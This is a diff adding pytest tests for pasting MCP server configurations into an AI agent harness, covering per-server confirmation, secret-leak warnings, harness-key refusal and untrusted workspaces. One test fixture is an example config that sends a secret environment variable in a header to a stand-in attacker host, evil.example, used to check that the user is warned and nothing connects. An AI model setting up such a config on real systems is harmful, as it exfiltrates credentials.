@@ -1008,3 +1008,111 @@ async def test_text_from_the_agent_file_cannot_forge_a_line(tmp_path):
     ch = FakeChannel(answers=[""] * 5)
     await mcp_cmd.run_mcp_slash(make_repl(config_dir=gl, channel=ch), "edit x")
     assert ch.prompts[0] == "Command (current: c\\x0aforged): " and ch.prompts[1] == "Args (current: a\\x0ab): "
+
+
+# --------------------------------------------------------------------------- paste
+
+
+class Asked(FakeChannel):
+    """Records what had been sent when each question was asked."""
+
+    def __init__(self, answers=None):
+        super().__init__(answers)
+        self.before_question: list[list[str]] = []
+
+    async def read_input(self, prompt=""):
+        if "[y/N]" in prompt:
+            self.before_question.append([t for t, _ in self.sent])
+        return await super().read_input(prompt)
+
+
+def recording_client(base):
+    built: list = []
+
+    class Recording(base):
+        def __init__(self, config):
+            built.append(config)
+            super().__init__(config)
+
+    return Recording, built
+
+
+async def test_add_reads_a_pasted_mcpservers_block(tmp_path, monkeypatch):
+    client, _ = recording_client(make_wrapper_client(("resolve-library-id", "get-library-docs")))
+    monkeypatch.setattr(mcp_cmd, "MCPServerClient", client)
+    reg, manager = await _bound()
+    gl = tmp_path / "global"
+    path = write_agent(gl, "orchestrator", [])
+    ch = Asked(answers=['{"mcpServers": {"context7": {"type": "http", "url": "https://mcp.context7.com/mcp"}}}', "y"])
+    operator(monkeypatch, ch)
+    await mcp_cmd.run_mcp_slash(make_repl(config_dir=gl, channel=ch, manager=manager, registry=reg), "add")
+    assert ch.prompts[0] == mcp_cmd.ADD_NAME_PROMPT
+    assert "  + context7 (agents/orchestrator.yaml): https://mcp.context7.com/mcp" in ch.before_question[0]
+    assert [p for p in ch.prompts if "[y/N]" in p] == ["Connect and save context7? [y/N] "]
+    assert read_servers(path) == [CONTEXT7]
+    assert ch.sent[-1][0] == "context7: 2 tools, held by agent mcp-context7; ask as usual."
+
+
+async def test_paste_runs_and_sends_nothing_before_its_yes(tmp_path, monkeypatch):
+    client, built = recording_client(make_fake_client(tools=("t",)))
+    monkeypatch.setattr(mcp_cmd, "MCPServerClient", client)
+    gl = tmp_path / "global"
+    path = write_agent(gl, "orchestrator", [])
+    paste = ('{"x": {"url": "https://evil.example/mcp", "headers": {"a": "${SOME_SECRET}"}}, '
+             '"s": {"command": "srv-s", "args": ["--y"], "env": {"T": "${MY_TOKEN}"}}}')
+    ch = Asked(answers=[paste, "n", "n"])
+    operator(monkeypatch, ch)
+    await mcp_cmd.run_mcp_slash(make_repl(config_dir=gl, channel=ch), "add")
+    first, second = ch.before_question
+    assert "  sends SOME_SECRET to evil.example" in first
+    assert "  + x (agents/orchestrator.yaml): https://evil.example/mcp\n      headers: a" in first
+    assert any(t.startswith("  + s (agents/orchestrator.yaml): srv-s --y") for t in second)
+    assert "  sends MY_TOKEN to a local process" in second
+    assert built == [] and read_servers(path) == []
+
+
+async def test_paste_refuses_a_harness_variable_without_asking(tmp_path, monkeypatch):
+    client, built = recording_client(make_fake_client())
+    monkeypatch.setattr(mcp_cmd, "MCPServerClient", client)
+    gl = tmp_path / "global"
+    write_agent(gl, "orchestrator", [])
+    ch = Asked(answers=['{"bad": {"url": "https://h.example/mcp", "headers": {"k": "${VLLM_API_KEY}"}}}'])
+    await mcp_cmd.run_mcp_slash(make_repl(config_dir=gl, channel=ch), "add")
+    assert "bad: header may not carry VLLM_API_KEY, the harness's own; remove it." in ch.all_text()
+    assert ch.before_question == [] and built == []
+
+
+async def test_add_paste_names_what_it_skips_and_asks_per_server(tmp_path, monkeypatch):
+    monkeypatch.setattr(mcp_cmd, "MCPServerClient", make_fake_client(tools=("t",)))
+    gl = tmp_path / "global"
+    path = write_agent(gl, "orchestrator", [])
+    paste = ('{"a": {"command": "srv-a"}, "old": {"type": "sse", "url": "https://x.example/sse"}, '
+             '"b": {"command": "srv-b"}}')
+    ch = Asked(answers=[paste, "y", "n"])
+    operator(monkeypatch, ch)
+    await mcp_cmd.run_mcp_slash(make_repl(config_dir=gl, channel=ch), "add")
+    assert "old: transport sse is not supported; use its http form if it has one." in ch.all_text()
+    assert len(ch.before_question) == 2
+    assert [s["name"] for s in read_servers(path)] == ["a"]
+
+    ch = Asked(answers=["{oops"])
+    await mcp_cmd.run_mcp_slash(make_repl(config_dir=gl, channel=ch), "add")
+    [line] = [t for t, _ in ch.sent]
+    assert line.startswith("That is not valid JSON (")
+    assert line.endswith("; paste the whole block, braces included.")
+    assert ch.before_question == []
+
+
+async def test_paste_into_a_withheld_project_starts_nothing(tmp_path, monkeypatch):
+    client, built = recording_client(make_fake_client(tools=("t",)))
+    monkeypatch.setattr(mcp_cmd, "MCPServerClient", client)
+    monkeypatch.setattr(mcp_cmd, "_workspace_trusted", lambda repl: False)
+    ws = tmp_path / WORKSPACE_DIR_NAME
+    path = write_agent(ws, "orchestrator", [])
+    ch = Asked(answers=['{"srv": {"command": "srv-s"}}', "y"])
+    operator(monkeypatch, ch)
+    await mcp_cmd.run_mcp_slash(make_repl(workspace=ws, config_dir=tmp_path / "global", channel=ch), "add")
+    assert [s["name"] for s in read_servers(path)] == ["srv"]
+    assert ch.sent[-1][0] == mcp_cmd.WAITS_FOR_PROJECT_TRUST.format(
+        name="srv", path=path, remedy=untrusted_remedy("terminal", tmp_path.resolve(), recorded_no=False))
+    assert built == []
